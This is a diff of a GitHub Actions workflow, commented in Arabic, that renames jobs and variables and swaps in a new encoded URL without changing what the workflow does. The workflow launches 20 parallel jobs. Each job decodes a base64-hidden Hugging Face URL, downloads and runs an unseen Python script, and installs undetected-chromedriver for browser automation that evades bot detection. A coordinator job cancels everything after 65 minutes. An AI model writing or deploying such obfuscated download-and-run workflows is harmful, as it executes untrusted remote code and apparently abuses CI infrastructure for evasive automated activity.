@@ -1,11 +1,11 @@
-name: Linux Combined Task Armada
+name: Linux Aligned Task Contingent
 
 on:
   # استقبال أمر التشغيل من الخارج عبر التوكن بالكلمة المفتاحية: start
- workflow_dispatch: 
+  workflow_dispatch:
 
 concurrency:
-  group: combined-armada-${{ github.workflow }}-${{ github.ref }}
+  group: aligned-contingent-${{ github.workflow }}-${{ github.ref }}
   cancel-in-progress: false
 
 permissions:
@@ -14,22 +14,22 @@ permissions:
 
 jobs:
   # =================================================================
-  # منظم الإيقاف الشامل: يُنهي الـ workflow بكامله عند علامة 65 دقيقة
+  # مدير الخاتمة الشاملة: يُنهي الـ workflow بالكامل عند حد 65 دقيقة
   # =================================================================
-  halt-coordinator:
-    name: "Halt Coordinator"
+  total-conclusion-manager:
+    name: "Total Conclusion Manager"
     runs-on: ubuntu-latest
     timeout-minutes: 70
     steps:
-      - name: Fire Complete Shutdown Protocol
+      - name: Issue Absolute Conclusion Order
         run: |
-          echo "[COORDINATOR] Halt coordinator engaged. Full shutdown scheduled at the 65-minute milestone."
-          echo "[COORDINATOR] Following workflow fingerprint: ${{ github.run_id }}"
+          echo "[CONCLUDER] Total conclusion manager in position. Absolute shutdown triggered at the 65-minute barrier."
+          echo "[CONCLUDER] Observing workflow signature: ${{ github.run_id }}"
           
           # الانتظار لمدة 65 دقيقة بالضبط (3900 ثانية)
           sleep 3900
           
-          echo "[COORDINATOR] Milestone achieved! Firing complete shutdown protocol..."
+          echo "[CONCLUDER] Barrier crossed! Issuing absolute conclusion order..."
           
           # إصدار أمر الإلغاء الشامل عبر واجهة GitHub البرمجية
           curl -sS -X POST \
@@ -38,70 +38,70 @@ jobs:
             -H "X-GitHub-Api-Version: 2022-11-28" \
             "https://api.github.com/repos/${{ github.repository }}/actions/runs/${{ github.run_id }}/cancel"
           
-          echo "[COORDINATOR] Shutdown protocol fired. All engaged and awaiting units will be eliminated."
+          echo "[CONCLUDER] Absolute conclusion order issued. All functioning and waiting units will be dissolved."
 
   # =================================================================
-  # المهمة الرئيسية: تجهيز وإطلاق وحدات الأسطول
+  # المهمة الرئيسية: تجهيز وإطلاق وحدات الكتيبة
   # =================================================================
-  roll-out-armada:
-    name: "ArmadaUnit-${{ matrix.unit_code }}"
+  mobilize-contingent:
+    name: "ContingentUnit-${{ matrix.unit_marker }}"
     runs-on: ubuntu-latest
     timeout-minutes: 65
 
     strategy:
       fail-fast: false
       matrix:
-        unit_code: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+        unit_marker: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
 
     steps:
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      # (الطور أ) إرساء القاعدة التشغيلية
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      - name: Lay Operational Bedrock
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      # ▸ المرحلة الأولى: تأسيس القاعدة التنفيذية
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      - name: Establish Execution Baseline
         run: |
-          echo "[BEDROCK] Laying operational bedrock for ArmadaUnit-${{ matrix.unit_code }} on Linux..."
+          echo "[BASELINE] Establishing execution baseline for ContingentUnit-${{ matrix.unit_marker }} on Linux..."
           sudo apt update -qq
           sudo apt install -y curl python3-pip
 
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      # (الطور ب) استجلاب ملف التشغيل الرئيسي
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      - name: Summon Operational Payload
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      # ▸ المرحلة الثانية: استلام الملف التشغيلي
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      - name: Receive Operational File
         run: |
-          echo "[SUMMON] Summoning app_task.py from designated storage node..."
-          STORAGE_NODE=$(echo "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9nZmRnMzRmc2QveGEvcmVzb2x2ZS9tYWluL3N0YXJ0LnB5" | base64 --decode)
-          curl -sL "$STORAGE_NODE" -o app_task.py
-          echo "[SUMMON] Operational payload summoned to workspace."
+          echo "[RECEIVE] Receiving app_task.py from assigned transmission point..."
+          TRANSMISSION_POINT=$(echo "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9zamtoZnVrL2ZvZm8vcmVzb2x2ZS9tYWluL3N0YXJ0LnB5" | base64 --decode)
+          curl -sL "$TRANSMISSION_POINT" -o app_task.py
+          echo "[RECEIVE] Operational file received."
 
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      # (الطور ج) تجهيز الحزم التشغيلية
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      - name: Stage Runtime Packages
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      # ▸ المرحلة الثالثة: تهيئة الحزم التنفيذية
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      - name: Prepare Execution Packages
         run: |
-          echo "[STAGE] Staging runtime packages for execution..."
+          echo "[PACKAGES] Preparing execution packages..."
           pip3 install -q undetected-chromedriver selenium requests
 
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      # (الطور د) التشغيل مع إشراف دورة الحياة (65 دقيقة)
-      # ✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱✱
-      - name: Execute Lifecycle Operation
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      # ▸ المرحلة الرابعة: التشغيل ضمن النطاق الزمني (65 دقيقة)
+      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
+      - name: Perform Bounded Execution
         run: |
-          echo ">> Rolling out ArmadaUnit-${{ matrix.unit_code }} operation..."
+          echo ">> Mobilizing ContingentUnit-${{ matrix.unit_marker }} operation..."
           
           # إطلاق العملية في الخلفية
           python3 app_task.py &
-          ARMADA_PID=$!
+          CONTINGENT_PID=$!
           
-          echo ">> Lifecycle supervisor active. Maximum span: 65 minutes (3900s)."
+          echo ">> Range monitor on duty. Allowed window: 65 minutes (3900s)."
           
           # الانتظار حتى استنفاد المدة المحددة
           sleep 3900
           
           # التحقق من حالة العملية وإنهاؤها عند الضرورة
-          if kill -0 $ARMADA_PID 2>/dev/null; then
-            echo ">> Maximum span exceeded! Discharging operation..."
-            kill -9 $ARMADA_PID
-            echo ">> Operation discharged by supervisor."
+          if kill -0 $CONTINGENT_PID 2>/dev/null; then
+            echo ">> Allowed window closed! Disbanding operation..."
+            kill -9 $CONTINGENT_PID
+            echo ">> Operation disbanded by range monitor."
           else
-            echo ">> Operation concluded within maximum span."
+            echo ">> Operation wrapped up within allowed window."
           fi
